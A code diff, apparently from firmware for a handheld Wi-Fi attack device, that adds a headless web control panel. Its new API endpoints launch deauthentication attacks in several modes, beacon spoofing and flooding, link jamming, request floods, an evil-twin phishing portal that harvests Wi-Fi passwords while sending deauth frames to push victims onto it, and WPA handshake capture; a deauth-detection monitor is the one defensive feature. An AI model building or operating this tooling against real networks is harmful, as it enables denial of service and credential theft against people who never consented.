+      case WTASK_BEACON_RANDOM: return "beacon_random";
+      case WTASK_BLE: return "ble";
+      case WTASK_DEEP_SCAN: return "deep_scan";
+      default: break;
+    }
+  }
+  if (g_detectWebRunning) return "attack_detect";
+  if (g_monitorWebRunning) return "packet_monitor";
+  if (beaconAttackRunning) return "custom_beacon";
+  if (g_deauthState.running) return "deauth";
+  if (hs_sniffer_running) return "handshake";
+  if (web_test_active) return "phishing";
+  return "idle";
+}
+
+// ===== 攻击帧检测（Web 非阻塞版） =====
+static void resetAttackDetectStatsForWeb() {
+  g_totalDeauth = 0;
+  g_totalDisassoc = 0;
+  g_suspects.clear();
+  g_tempCounts.clear();
+  g_promiscCbHits = 0;
+  g_mgmtFramesSeen = 0;
+  for (int i = 0; i < 16; i++) g_subtypeHistogram[i] = 0;
+  g_evHead = 0;
+  g_evTail = 0;
+  g_lastDetectKind = 0;
+  g_lastReason = 0;
+  g_detectDeauthCount = 0;
+  g_detectDisassocCount = 0;
+}
+
+void startAttackDetectWeb() {
+  resetAttackDetectStatsForWeb();
+  g_currentChannelGroup = CHANNEL_GROUP_24G_5G_COMMON;
+  g_attackDetectChIndex = 0;
+  g_detectWebSeenInDwell = false;
+  startAttackDetection();
+  g_detectWebRunning = true;
+  g_detectWebDwellStartMs = millis();
+  Serial.println("[WebDetect] 攻击帧检测已启动");
+}
+
+void processAttackDetectWeb() {
+  if (!g_detectWebRunning) return;
+  unsigned long now = millis();
+  // 处理事件队列：更新总计与可疑记录
+  while (g_evTail != g_evHead) {
+    DetectEvent ev = g_evBuf[g_evTail];
+    g_evTail = (g_evTail + 1) & 63;
+    if (ev.kind == 0xC0) g_totalDeauth++; else if (ev.kind == 0xA0) g_totalDisassoc++;
+    g_detectWebSeenInDwell = true;
+    int tIdx = -1;
+    for (size_t j = 0; j < g_tempCounts.size(); j++) {
+      bool eq = true;
+      for (int k = 0; k < 6; k++) if (g_tempCounts[j].bssid[k] != ev.mac[k]) { eq = false; break; }
+      if (eq) { tIdx = (int)j; break; }
+    }
+    if (tIdx == -1) {
+      TempCount tc; memcpy(tc.bssid, ev.mac, 6);
+      tc.d = (ev.kind == 0xC0) ? 1 : 0;
+      tc.a = (ev.kind == 0xA0) ? 1 : 0;
+      g_tempCounts.push_back(tc);
+    } else {
+      if (ev.kind == 0xC0) g_tempCounts[tIdx].d++; else g_tempCounts[tIdx].a++;
+    }
+    int cntIdx = (tIdx == -1) ? (int)g_tempCounts.size() - 1 : tIdx;
+    unsigned int sum = g_tempCounts[cntIdx].d + g_tempCounts[cntIdx].a;
+    if (sum >= 5) {
+      int sIdx = -1;
+      for (size_t i = 0; i < g_suspects.size(); i++) {
+        bool eq = true;
+        for (int k = 0; k < 6; k++) if (g_suspects[i].bssid[k] != ev.mac[k]) { eq = false; break; }
+        if (eq) { sIdx = (int)i; break; }
+      }
+      if (sIdx == -1) {
+        SuspectRecord rec;
+        memcpy(rec.bssid, ev.mac, 6);
+        rec.deauthCount = g_tempCounts[cntIdx].d;
+        rec.disassocCount = g_tempCounts[cntIdx].a;
+        rec.lastSeenMs = ev.ts;
+        g_suspects.push_back(rec);
+      } else {
+        g_suspects[sIdx].deauthCount += (ev.kind == 0xC0);
+        g_suspects[sIdx].disassocCount += (ev.kind == 0xA0);
+        g_suspects[sIdx].lastSeenMs = ev.ts;
+      }
+    }
+  }
+
+  // 信道轮换：基础 1s，检测到帧则延长到 2s
+  unsigned long dwellLimit = g_detectWebSeenInDwell ? 2000UL : 1000UL;
+  if (now - g_detectWebDwellStartMs >= dwellLimit) {
+    int total = 0;
+    const uint8_t* channels = getCurrentChannelGroup(total);
+    if (total > 0) {
+      g_attackDetectChIndex = (g_attackDetectChIndex + 1) % total;
+      wext_set_channel(WLAN0_NAME, channels[g_attackDetectChIndex]);
+      g_detectWebDwellStartMs = now;
+      g_detectWebSeenInDwell = false;
+      g_tempCounts.clear();
+    }
+  }
+}
+
+void stopAttackDetectWeb() {
+  if (!g_detectWebRunning) return;
+  g_detectWebRunning = false;
+  stopAttackDetection();
+  restoreWebUiChannel();
+  Serial.println("[WebDetect] 攻击帧检测已停止");
+}
+
+// 切换攻击帧检测信道组（Web 按钮）
+static void switchDetectGroupWeb() {
+  if (!g_detectWebRunning) return;
+  switchToNextChannelGroup();
+  g_detectWebDwellStartMs = millis();
+  g_detectWebSeenInDwell = false;
+  g_tempCounts.clear();
+}
+
+// ===== 数据包监视（Web 非阻塞版） =====
+void startMonitorWeb() {
+  startPacketDetection();
+  g_monitorWebRunning = true;
+  g_monitorWebLastHistMs = millis();
+  Serial.println("[WebMonitor] 数据包监视已启动");
+}
+
+void processMonitorWeb() {
+  if (!g_monitorWebRunning) return;
+  unsigned long now = millis();
+  if (now - g_monitorWebLastHistMs >= 500) {
+    g_monitorWebLastHistMs = now;
+    g_packetDetectHistory[g_packetDetectHistoryIndex] = g_packetCount;
+    g_packetDetectHistoryIndex = (g_packetDetectHistoryIndex + 1) % 64;
+    g_packetCount = 0;
+  }
+}
+
+void stopMonitorWeb() {
+  if (!g_monitorWebRunning) return;
+  g_monitorWebRunning = false;
+  stopPacketDetection();
+  restoreWebUiChannel();
+  Serial.println("[WebMonitor] 数据包监视已停止");
+}
+
+// 设置监视信道（Web）
+static void setMonitorChannelWeb(int ch) {
+  if (ch < 1 || ch > 165) return;
+  if (g_using24G) {
+    int found = -1;
+    for (int i = 0; i < channels24GCount; i++) if (channels24G[i] == ch) { found = i; break; }
+    if (found >= 0) { g_currentChannelListIndex = found; }
+    else { // 目标为 5G 信道
+      g_using24G = false;
+      g_currentChannelListIndex = 0;
+      for (int i = 0; i < channels5GCount; i++) if (channels5G[i] == ch) { g_currentChannelListIndex = i; break; }
+    }
+  } else {
+    int found = -1;
+    for (int i = 0; i < channels5GCount; i++) if (channels5G[i] == ch) { found = i; break; }
+    if (found >= 0) { g_currentChannelListIndex = found; }
+    else {
+      g_using24G = true;
+      g_currentChannelListIndex = 0;
+      for (int i = 0; i < channels24GCount; i++) if (channels24G[i] == ch) { g_currentChannelListIndex = i; break; }
+    }
+  }
+  g_packetDetectChannel = ch;
+  wext_set_channel(WLAN0_NAME, ch);
+  g_packetDetectLastChannelSwitch = millis();
+  g_packetCount = 0;
+}
+
+// 深度扫描（Web 版）：暂停 AP -> STA 多策略扫描 -> 恢复 AP
+void performWebDeepScan() {
+  g_deepScanRequested = false;
+  g_deepScanning = true;
+  g_scanDone = false;
+  Serial.println("[WebDeepScan] 开始深度扫描，暂停 Web AP...");
+  stopDNSServer();
+  stopWebServer();
+  delay(100);
+  wifi_off();
+  delay(200);
+  wifi_on(RTW_MODE_STA);
+  delay(200);
+  scan_results.clear();
+  SelectedVector.clear();
+  selectedFlags.clear();
+  performAdvancedDeepScan();
+  selectedFlags.assign(scan_results.size(), 0);
+  g_scanDone = true;
+  Serial.println("[WebDeepScan] 扫描完成，恢复 Web AP...");
+  wifi_off();
+  delay(200);
+  wifi_on(RTW_MODE_AP);
+  delay(300);
+  char channel_str[4];
+  sprintf(channel_str, "%d", WEB_UI_CHANNEL);
+  if (!WiFi.apbegin(WEB_UI_SSID, WEB_UI_PASSWORD, channel_str, 0)) {
+    delay(300);
+    WiFi.apbegin(WEB_UI_SSID, WEB_UI_PASSWORD, channel_str, 0);
+  }
+  IPAddress apIp;
+  unsigned long t0 = millis();
+  do { apIp = WiFi.localIP(); delay(50); } while (apIp[0] == 0 && millis() - t0 < 2000);
+  startWebUIServices(apIp);
+  startWebUILED();
+  g_deepScanning = false;
+  Serial.println("[WebDeepScan] Web AP 已恢复");
+}
+
+// 网页请求的 WiFi 扫描：短暂关闭 AP 切到 STA 扫描，完成后自动恢复 WebUI AP 与服务。
+// 由 handleWebUI() 在响应客户端后调用。
+void performWebScan() {
+  g_webScanRequested = false;
+  g_webScanning = true;
+  g_scanDone = false;
+  Serial.println("[WebScan] 开始扫描，暂停 Web AP...");
+
+  stopDNSServer();
+  stopWebServer();
+
+  delay(100); // 给客户端留出发送响应的时间
+  wifi_off();
+  delay(200);
+  wifi_on(RTW_MODE_STA);
+  delay(200);
+
+  scan_results.clear();
+  SelectedVector.clear();
+  selectedFlags.clear();
+
+  unsigned long startMs = millis();
+  if (wifi_scan_networks(scanResultHandler, NULL) == RTW_SUCCESS) {
+    const unsigned long SCAN_TIMEOUT_MS = 4000;
+    while (!g_scanDone && (millis() - startMs) < SCAN_TIMEOUT_MS) {
+      delay(10);
+    }
+  } else {
+    Serial.println("[WebScan] wifi_scan_networks 启动失败");
+    g_scanDone = true;
+  }
+  selectedFlags.assign(scan_results.size(), 0);
+  Serial.print("[WebScan] 扫描完成，找到 ");
+  Serial.println(scan_results.size());
+
+  // 恢复 WebUI AP 模式
+  wifi_off();
+  delay(200);
+  wifi_on(RTW_MODE_AP);
+  delay(300);
+  char channel_str[4];
+  sprintf(channel_str, "%d", WEB_UI_CHANNEL);
+  if (!WiFi.apbegin(WEB_UI_SSID, WEB_UI_PASSWORD, channel_str, 0)) {
+    Serial.println("[WebScan] AP 恢复失败，重试...");
+    delay(300);
+    WiFi.apbegin(WEB_UI_SSID, WEB_UI_PASSWORD, channel_str, 0);
+  }
+  IPAddress apIp;
+  unsigned long t0 = millis();
+  do { apIp = WiFi.localIP(); delay(50); } while (apIp[0] == 0 && millis() - t0 < 2000);
+  startWebUIServices(apIp);
+  startWebUILED();
+
+  g_webScanning = false;
+  Serial.println("[WebScan] Web AP 已恢复");
+}
+
 // 处理Web UI
 void handleWebUI() {
-  // 检查按钮操作
-  if (digitalRead(BTN_BACK) == LOW) {
+  // 检查按钮操作（仅屏幕可用时走可见确认弹窗；无屏模式禁用按键退出）
+  if (g_displayReady && digitalRead(BTN_BACK) == LOW) {
     // 稳定按键状态，为确认弹窗做准备
     stabilizeButtonState();
     
@@ -7720,7 +8262,84 @@ void handleWebUI() {
       handleWebClient(client);
     }
   }
-  
+
+  // 请求启动密码钓鱼（响应发出后切换 AP 并开始钓鱼）
+  if (g_phishingStartRequested) {
+    g_phishingStartRequested = false;
+    g_phishingStopRequested = false;
+    web_ui_active = false;
+    g_webUILocked = false;
+    g_taskStop = false;
+    g_activeWebTask = WTASK_NONE;
+    stopAttackDetectWeb();
+    stopMonitorWeb();
+    bool ok = startWebTest();
+    if (!ok || !web_test_active) {
+      g_restoreWebUIRequested = true;
+    }
+    return;
+  }
+
+  // 执行网页请求的深度扫描 / 普通扫描（其他任务运行时不执行）
+  if (g_webScanRequested) {
+    if (!g_deauthState.running && !beaconAttackRunning && !hs_sniffer_running && !readyToSniff &&
+        !g_detectWebRunning && !g_monitorWebRunning && g_activeWebTask == WTASK_NONE && g_pendingWebTask == WTASK_NONE) {
+      performWebScan();
+      return;
+    } else {
+      g_webScanRequested = false;
+    }
+  }
+  if (g_deepScanRequested) {
+    if (!g_deauthState.running && !beaconAttackRunning && !hs_sniffer_running && !readyToSniff &&
+        !g_detectWebRunning && !g_monitorWebRunning && g_activeWebTask == WTASK_NONE && g_pendingWebTask == WTASK_NONE) {
+      performWebDeepScan();
+      return;
+    } else {
+      g_deepScanRequested = false;
+    }
+  }
+
+  // 启动等待中的阻塞任务（响应已发送）
+  if (g_pendingWebTask != WTASK_NONE) {
+    int task = g_pendingWebTask;
+    g_pendingWebTask = WTASK_NONE;
+    g_activeWebTask = task;
+    g_taskStop = false;
+    Serial.print("[WebTask] 开始执行任务: "); Serial.println(activeTaskName());
+    switch (task) {
+      case WTASK_LINK_JAMMER: LinkJammer(); break;
+      case WTASK_BEACON_TAMPER: BeaconTamper(); break;
+      case WTASK_REQUEST_FLOOD: RequestFlood(); break;
+      case WTASK_BEACON_CLONE: Beacon(); break;
+      case WTASK_BEACON_STABLE: StableBeacon(); break;
+      case WTASK_BEACON_RANDOM: RandomBeacon(); break;
+      case WTASK_BLE: bleStartWebTask(g_pendingBleKind); break;
+      default: break;
+    }
+    g_activeWebTask = WTASK_NONE;
+    g_taskStop = false;
+    stopAttackLED();
+    restoreWebUiChannel();
+    Serial.println("[WebTask] 任务已结束");
+    return;
+  }
+
+  // 非阻塞攻击状态推进
+  if (g_deauthState.running) {
+    switch (g_deauthState.mode) {
+      case ATTACK_SINGLE: processSingleAttack(); break;
+      case ATTACK_MULTI: processMultiAttack(); break;
+      case ATTACK_AUTO_SINGLE: processAutoSingleAttack(); break;
+      case ATTACK_AUTO_MULTI: processAutoMultiAttack(); break;
+      case ATTACK_ALL: processAllAttack(); break;
+      case ATTACK_BEACON_DEAUTH: processBeaconDeauthAttack(); break;
+      default: break;
+    }
+  }
+  processAttackDetectWeb();
+  processMonitorWeb();
+
   // 执行自定义SSID信标攻击（非阻塞）
   if (beaconAttackRunning) {
     executeCustomBeaconFromWeb();
@@ -7730,7 +8349,7 @@ void handleWebUI() {
   static unsigned long last_status_update = 0;
   if (currentTime - last_status_update >= 1000) {
     last_status_update = currentTime;
-    displayWebUIStatus();
+    if (g_displayReady) displayWebUIStatus();
   }
 }
 
@@ -7742,19 +8361,30 @@ void handleWebTest() {
   static unsigned long lastBackTime = 0;
   static unsigned long lastOkTime = 0;
   
-  // 主导航与页面绘制
-  if (webtest_ui_page == 0) {
-    drawWebTestMain();
-  } else if (webtest_ui_page == 1) {
-    drawWebTestInfo();
-  } else if (webtest_ui_page == 2) {
-    drawWebTestPasswords();
-  } else if (webtest_ui_page == 3) {
-    drawWebTestStatus();
+  // Web 请求停止钓鱼
+  if (g_phishingStopRequested) {
+    g_phishingStopRequested = false;
+    stopWebTest();
+    g_restoreWebUIRequested = true;
+    return;
+  }
+
+  // 主导航与页面绘制（无屏模式跳过）
+  if (g_displayReady) {
+    if (webtest_ui_page == 0) {
+      drawWebTestMain();
+    } else if (webtest_ui_page == 1) {
+      drawWebTestInfo();
+    } else if (webtest_ui_page == 2) {
+      drawWebTestPasswords();
+    } else if (webtest_ui_page == 3) {
+      drawWebTestStatus();
+    }
   }
 
   // 按键处理
   unsigned long currentTime = millis();
+  if (g_displayReady) {
   if (digitalRead(BTN_BACK) == LOW) {
     if (currentTime - lastBackTime <= DEBOUNCE_DELAY) return;
     if (webtest_ui_page == 0) {
@@ -7826,6 +8456,7 @@ void handleWebTest() {
     }
     lastOkTime = currentTime;
   }
+  }
 
   // 钓鱼期间：周期性发送去认证诱发（增强版发包逻辑）
   // 使用增强版批量发送：支持双向攻击和更多原因码
@@ -7885,6 +8516,7 @@ void handleWebTest() {
 
 // 显示Web UI状态
 void displayWebUIStatus() {
+  if (!g_displayReady) return;
   display.clearDisplay();
   u8g2_for_adafruit_gfx.setFontMode(1);
   u8g2_for_adafruit_gfx.setForegroundColor(SSD1306_WHITE);
@@ -8029,10 +8661,10 @@ void handleWebClient(WiFiClient& client) {
     client.print(hdr);
     client.print(body);
   }
-  // 处理不同的请求路径（精简为自定义信标功能）
+  // 处理不同的请求路径
   else if (path == "/" || path == "/index.html") {
-    // 如果是快速抓包模式，显示抓包下载页面，否则显示Web UI页面
-    if (quick_capture_completed) {
+    // 无屏 WebUI 控制台模式下始终显示控制台页面，快速抓包结果在控制台内查看/下载
+    if (quick_capture_completed && !web_ui_active) {
       sendQuickCapturePage(client);
     } else {
       sendWebPage(client);
@@ -8121,18 +8753,337 @@ void handleWebClient(WiFiClient& client) {
   } else if (path == "/capture/status") {
     // 抓包状态API
     sendCaptureStatus(client);
-  } else if (method == "POST" && path == "/stop") {
-    // minimal stop for custom beacon
+  } else if (method == "POST" && (path == "/stop" || path == "/api/stop")) {
+    // 停止所有攻击/任务：信标、解认证、抓包、检测、监视、扫描、BLE 等
     beaconAttackRunning = false;
     becaonstate = 0;
+    g_webScanRequested = false;
+    g_deepScanRequested = false;
+    g_taskStop = true; // 通知阻塞式任务在下一轮退出
+    if (g_deauthState.running) stopAttack();
+    if (readyToSniff || hs_sniffer_running) {
+      readyToSniff = false;
+      hs_sniffer_running = false;
+    }
+    quick_capture_active = false;
+    stopAttackDetectWeb();
+    stopMonitorWeb();
     stopAttackLED();
-    String resp = "{\"success\":true,\"message\":\"stopped\"}";
-    String hdr = "HTTP/1.1 200 OK\r\n";
-    hdr += "Content-Type: application/json\r\n";
-    hdr += "Content-Length: " + String(resp.length()) + "\r\n";
-    hdr += "Connection: close\r\n\r\n";
-    client.print(hdr);
-    client.print(resp);
+    restoreWebUiChannel();
+    sendJsonResponse(client, "{\"success\":true,\"message\":\"stopped\"}");
+  } else if (method == "POST" && path == "/api/scan") {
+    // 请求 WiFi 扫描：响应发出后由 loop 执行，扫描期间 AP 会短暂断开
+    if (g_webScanning || g_webScanRequested) {
+      sendJsonResponse(client, "{\"ok\":true,\"already\":true}");
+    } else if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      g_webScanRequested = true;
+      g_scanDone = false;
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (path == "/api/status") {
+    // 控制台统一状态
+    String json = "{";
+    json += "\"attacking\":" + String(g_deauthState.running ? "true" : "false") + ",";
+    json += "\"mode\":" + String((int)g_deauthState.mode) + ",";
+    json += "\"packets\":" + String((unsigned long)g_deauthState.packetCount) + ",";
+    json += "\"scanning\":" + String(g_webScanning ? "true" : "false") + ",";
+    json += "\"scanDone\":" + String(g_scanDone ? "true" : "false") + ",";
+    json += "\"deepScanning\":" + String(g_deepScanning ? "true" : "false") + ",";
+    json += "\"task\":\"" + String(activeTaskName()) + "\",";
+    json += "\"taskId\":" + String(g_activeWebTask) + ",";
+    json += "\"pendingTask\":" + String(g_pendingWebTask) + ",";
+    json += "\"beaconAttackRunning\":" + String(beaconAttackRunning ? "true" : "false") + ",";
+    json += "\"selectedCount\":" + String((unsigned long)SelectedVector.size()) + ",";
+    json += "\"selected\":[";
+    for (size_t i = 0; i < SelectedVector.size(); i++) {
+      if (i) json += ",";
+      json += String(SelectedVector[i]);
+    }
+    json += "],";
+
+    // 攻击帧检测状态
+    int dcTotal = 0;
+    const uint8_t* dc = getCurrentChannelGroup(dcTotal);
+    int dcCh = (dcTotal > 0 && g_attackDetectChIndex < dcTotal) ? dc[g_attackDetectChIndex] : 0;
+    json += "\"detectRunning\":" + String(g_detectWebRunning ? "true" : "false") + ",";
+    json += "\"detectDeauth\":" + String((unsigned long)g_totalDeauth) + ",";
+    json += "\"detectDisassoc\":" + String((unsigned long)g_totalDisassoc) + ",";
+    json += "\"detectChannel\":" + String(dcCh) + ",";
+    json += "\"detectGroup\":\"" + String(getCurrentChannelGroupName()) + "\",";
+    json += "\"detectSuspects\":[";
+    size_t sLimit = g_suspects.size() < 32 ? g_suspects.size() : 32;
+    for (size_t i = 0; i < sLimit; i++) {
+      if (i) json += ",";
+      char macBuf[20];
+      snprintf(macBuf, sizeof(macBuf), "%02X:%02X:%02X:%02X:%02X:%02X",
+               g_suspects[i].bssid[0], g_suspects[i].bssid[1], g_suspects[i].bssid[2],
+               g_suspects[i].bssid[3], g_suspects[i].bssid[4], g_suspects[i].bssid[5]);
+      String label = String(macBuf);
+      for (size_t r = 0; r < scan_results.size(); r++) {
+        bool eq = true;
+        for (int k = 0; k < 6; k++) if (scan_results[r].bssid[k] != g_suspects[i].bssid[k]) { eq = false; break; }
+        if (eq) { label = scan_results[r].ssid; break; }
+      }
+      json += "{\"bssid\":\"" + String(macBuf) + "\",\"ssid\":\"" + jsonEscape(label) + "\"";
+      json += ",\"deauth\":" + String((unsigned long)g_suspects[i].deauthCount);
+      json += ",\"disassoc\":" + String((unsigned long)g_suspects[i].disassocCount) + "}";
+    }
+    json += "],";
+
+    // 数据包监视状态
+    json += "\"monitorRunning\":" + String(g_monitorWebRunning ? "true" : "false") + ",";
+    json += "\"monitorChannel\":" + String(g_packetDetectChannel) + ",";
+    json += "\"monitorBand\":\"" + String(g_using24G ? "2.4G" : "5G") + "\",";
+    json += "\"monitorTotal\":" + String((unsigned long)g_packetDetectTotalPackets) + ",";
+    json += "\"monitorCurrent\":" + String((unsigned long)g_packetCount) + ",";
+    json += "\"monitorHistory\":[";
+    for (int i = 0; i < 64; i++) {
+      if (i) json += ",";
+      int idx = (g_packetDetectHistoryIndex + i) % 64;
+      json += String((unsigned long)g_packetDetectHistory[idx]);
+    }
+    json += "],";
+
+    // 抓包/快速抓包状态
+    json += "\"captureRunning\":" + String(hs_sniffer_running ? "true" : "false") + ",";
+    json += "\"captureCompleted\":" + String((quick_capture_completed || handshakeDataAvailable || isHandshakeCaptured) ? "true" : "false") + ",";
+    json += "\"captureHs\":" + String(capturedHandshake.frameCount) + ",";
+    json += "\"captureMgmt\":" + String(capturedManagement.frameCount) + ",";
+    json += "\"capturePcap\":" + String((unsigned long)globalPcapData.size()) + ",";
+    json += "\"captureMode\":" + String(quick_capture_mode) + ",";
+    json += "\"captureElapsed\":" + String(g_quickCaptureStartMs ? (unsigned long)((millis() - g_quickCaptureStartMs) / 1000) : 0UL) + ",";
+    json += "\"phishing\":" + String(web_test_active ? "true" : "false");
+    json += "}";
+    sendJsonResponse(client, json);
+  } else if (path == "/api/networks") {
+    // 返回最近一次扫描结果（最多 64 条）
+    String json;
+    json.reserve(1024);
+    json = "{\"scanning\":";
+    json += g_webScanning ? "true" : "false";
+    json += ",\"done\":";
+    json += g_scanDone ? "true" : "false";
+    json += ",\"count\":" + String((unsigned long)scan_results.size()) + ",\"networks\":[";
+    size_t limit = scan_results.size() < 64 ? scan_results.size() : 64;
+    for (size_t i = 0; i < limit; i++) {
+      const WiFiScanResult &r = scan_results[i];
+      if (i) json += ",";
+      json += "{\"i\":" + String((unsigned long)i);
+      json += ",\"ssid\":\"" + jsonEscape(r.ssid) + "\"";
+      json += ",\"bssid\":\"" + r.bssid_str + "\"";
+      json += ",\"ch\":" + String((unsigned long)r.channel);
+      json += ",\"rssi\":" + String((int)r.rssi);
+      json += ",\"sec\":" + String((int)r.security_type) + "}";
+    }
+    json += "]}";
+    sendJsonResponse(client, json);
+  } else if (method == "POST" && path == "/api/deepscan") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      g_deepScanRequested = true;
+      g_scanDone = false;
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (method == "POST" && path == "/api/deauth/start") {
+    // 按勾选索引(idx=0,2,5)设置目标并启动常规解认证攻击；mode 选择具体攻击模式
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      parseSelectedIndicesFromBody(request);
+      String mode = getFormParam(request, "mode");
+      if (mode.length() == 0) mode = "single";
+      bool needsTarget = (mode != "all");
+      if (needsTarget && SelectedVector.empty()) {
+        sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+      } else if (mode == "all" && scan_results.empty()) {
+        sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+      } else {
+        smartTargets.clear();
+        if (mode == "multi" || mode == "stable_multi" || mode == "stable") {
+          startMultiAttack();
+        } else if (mode == "auto_single") {
+          startAutoSingleAttack();
+        } else if (mode == "auto_multi") {
+          startAutoMultiAttack();
+        } else if (mode == "all") {
+          startAllAttack();
+        } else if (mode == "beacon_deauth") {
+          startBeaconDeauthAttack();
+        } else {
+          startSingleAttack();
+        }
+        String json = "{\"ok\":true,\"mode\":\"" + mode + "\",\"targets\":" + String((unsigned long)SelectedVector.size()) + "}";
+        sendJsonResponse(client, json);
+      }
+    }
+  } else if (method == "POST" && path == "/api/beacon/start") {
+    // 信标帧攻击：mode=random|clone|stable，band=mixed|5g|24g
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      String mode = getFormParam(request, "mode");
+      if (mode.length() == 0) mode = "clone";
+      String band = getFormParam(request, "band");
+      if (band == "5g" || band == "5G") beaconBandMode = 1;
+      else if (band == "24g" || band == "2.4g") beaconBandMode = 2;
+      else beaconBandMode = 0;
+      parseSelectedIndicesFromBody(request);
+      if ((mode == "clone" || mode == "stable") && SelectedVector.empty()) {
+        sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+      } else {
+        g_taskStop = false;
+        if (mode == "random") g_pendingWebTask = WTASK_BEACON_RANDOM;
+        else if (mode == "stable") g_pendingWebTask = WTASK_BEACON_STABLE;
+        else g_pendingWebTask = WTASK_BEACON_CLONE;
+        sendJsonResponse(client, "{\"ok\":true}");
+      }
+    }
+  } else if (method == "POST" && path == "/api/jammer/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else if (parseSelectedIndicesFromBody(request) == 0) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+    } else {
+      g_taskStop = false;
+      g_pendingWebTask = WTASK_LINK_JAMMER;
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (method == "POST" && path == "/api/tamper/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else if (parseSelectedIndicesFromBody(request) == 0) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+    } else {
+      g_taskStop = false;
+      g_pendingWebTask = WTASK_BEACON_TAMPER;
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (method == "POST" && path == "/api/flood/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else if (parseSelectedIndicesFromBody(request) == 0) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+    } else {
+      g_taskStop = false;
+      g_pendingWebTask = WTASK_REQUEST_FLOOD;
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (method == "POST" && path == "/api/detect/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      startAttackDetectWeb();
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (method == "POST" && path == "/api/detect/stop") {
+    stopAttackDetectWeb();
+    sendJsonResponse(client, "{\"ok\":true}");
+  } else if (method == "POST" && path == "/api/detect/group") {
+    switchDetectGroupWeb();
+    String json = "{\"ok\":true,\"group\":\"" + String(getCurrentChannelGroupName()) + "\"}";
+    sendJsonResponse(client, json);
+  } else if (method == "POST" && path == "/api/monitor/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      startMonitorWeb();
+      sendJsonResponse(client, "{\"ok\":true}");
+    }
+  } else if (method == "POST" && path == "/api/monitor/stop") {
+    stopMonitorWeb();
+    sendJsonResponse(client, "{\"ok\":true}");
+  } else if (method == "POST" && path == "/api/monitor/channel") {
+    if (g_monitorWebRunning) {
+      String ch = getFormParam(request, "ch");
+      if (ch.length() > 0) {
+        setMonitorChannelWeb(ch.toInt());
+      } else {
+        String dir = getFormParam(request, "dir");
+        if (dir == "prev") switchToPrevPacketDetectChannel();
+        else switchToNextPacketDetectChannel();
+      }
+    }
+    String json = "{\"ok\":true,\"channel\":" + String(g_packetDetectChannel) + "}";
+    sendJsonResponse(client, json);
+  } else if (method == "POST" && path == "/api/phishing/start") {
+    if (web_test_active) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"already\"}", 400);
+    } else if (g_webTestLocked) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"locked_need_reboot\"}", 400);
+    } else if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else {
+      parseSelectedIndicesFromBody(request);
+      String style = getFormParam(request, "style");
+      g_apSelectedPage = (style == "1" || style == "simple") ? (int)AP_WEB_TEST : (int)AP_WEB_ROUTER_AUTH;
+      g_phishingStartRequested = true;
+      sendJsonResponse(client, "{\"ok\":true,\"style\":" + String(g_apSelectedPage) + "}");
+    }
+  } else if (method == "POST" && path == "/api/quickcapture/start") {
+    if (isAnyTaskRunning()) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"busy\"}", 400);
+    } else if (parseSelectedIndicesFromBody(request) == 0) {
+      sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+    } else {
+      int sel = SelectedVector[0];
+      if (sel < 0 || sel >= (int)scan_results.size()) {
+        sendJsonResponse(client, "{\"ok\":false,\"error\":\"no_target\"}", 400);
+      } else {
+        WiFiScanResult selected = scan_results[sel];
+        memcpy(_selectedNetwork.bssid, selected.bssid, 6);
+        _selectedNetwork.ssid = selected.ssid;
+        _selectedNetwork.ch = selected.channel;
+        AP_Channel = String(selected.channel);
+        String mode = getFormParam(request, "mode");
+        if (mode == "1" || mode == "passive") {
+          quick_capture_mode = 1;
+          g_captureMode = CAPTURE_MODE_PASSIVE;
+          g_captureDeauthEnabled = false;
+        } else if (mode == "2" || mode == "efficient") {
+          quick_capture_mode = 2;
+          g_captureMode = CAPTURE_MODE_EFFICIENT;
+          g_captureDeauthEnabled = false;
+        } else {
+          quick_capture_mode = 0;
+          g_captureMode = CAPTURE_MODE_ACTIVE;
+          g_captureDeauthEnabled = true;
+        }
+        quick_capture_completed = false;
+        quick_capture_active = false;
+        quick_capture_start_time = millis();
+        g_quickCaptureStartMs = millis();
+        isHandshakeCaptured = false;
+        handshakeDataAvailable = false;
+        handshakeJustCaptured = false;
+        resetCaptureData();
+        resetGlobalHandshakeData();
+        readyToSniff = true;
+        hs_sniffer_running = true;
+        startHandshakeLED();
+        sendJsonResponse(client, "{\"ok\":true,\"mode\":" + String(quick_capture_mode) + "}");
+      }
+    }
